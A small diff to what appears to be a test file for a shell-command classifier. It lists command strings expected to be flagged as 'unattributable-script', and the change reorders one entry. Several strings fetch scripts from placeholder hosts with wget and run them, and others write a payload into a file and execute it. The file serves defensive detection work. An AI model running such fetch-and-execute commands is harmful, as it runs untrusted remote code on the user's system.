@@ -37,7 +37,7 @@ describe("evidence from every writer kind", () => {
     "wget -q https://x.test/i.sh; bash i.sh", "wget -qO run https://x.test/a && sh run", "gunzip -f x.sh.gz; bash x.sh",
     "dd if=/dev/zero of=s bs=1 count=0; sh s", `cd w; sed -i 's/x/${P}/' run.sh; ./run.sh`, `cd w; perl -pi -e 's/x/y/' s; sh s`,
     "cd w; truncate -s 0 s; sh s", "cp -t bin s && cd w && bin/s", "install -m 755 s bin/run && cd w && bin/run",
-    `cd w; echo '${P}' | tee -a s > /dev/null; bash s`, `for f in a; do echo '${P}'; done > s; bash s`,
+    `echo '${P}' | tee -a s > /dev/null; cd w; bash s`, `for f in a; do echo '${P}'; done > s; bash s`, // round 3k X1: cd after the write
   ]) OUT(c, "unattributable-script");
 });
 
